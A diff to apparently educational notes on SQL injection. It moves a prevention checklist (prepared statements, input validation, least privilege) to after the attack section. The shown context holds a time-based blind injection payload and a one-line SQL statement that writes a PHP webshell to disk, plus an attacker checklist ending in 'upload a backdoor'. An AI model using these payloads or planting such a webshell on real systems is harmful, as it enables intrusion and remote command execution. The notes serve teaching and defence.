@@ -156,16 +156,7 @@ http://www.example.com/item.php?id=34 and if(1=1, sleep(5), false)
 This will delay the app for 10 seconds.
 
 
-*What can you do with a SQL injection? hint: what does attacker want to achieve as end-goal?**'
-
-**What are the best way to prevent agains SQLi?**
-* Use of Prepared Statements (with Parameterized Queries)
-* Use of Stored Procedures
-* White List Input Validation
-* Escaping All User Supplied Input
-Secondary defenses:
-* Enforcing Least Privilege
-* Performing White List Input Validation as a Secondary Defense
+**What can you do with a SQL injection? hint: what does attacker want to achieve as end-goal?**
 
 ```
 # uploading webshell
@@ -177,6 +168,15 @@ SELECT "<?php exec($_GET['cmd']) ?>" INTO OUTFILE "/path/to/webshell.php"
 2. Fingerprint server.
 3. Enumerate data from the database.
 4. Upload a backdoor.
+
+**What are the best way to prevent agains SQLi?**
+* Use of Prepared Statements (with Parameterized Queries)
+* Use of Stored Procedures
+* White List Input Validation
+* Escaping All User Supplied Input
+Secondary defenses:
+* Enforcing Least Privilege
+* Performing White List Input Validation as a Secondary Defense
 
 # Resources
 
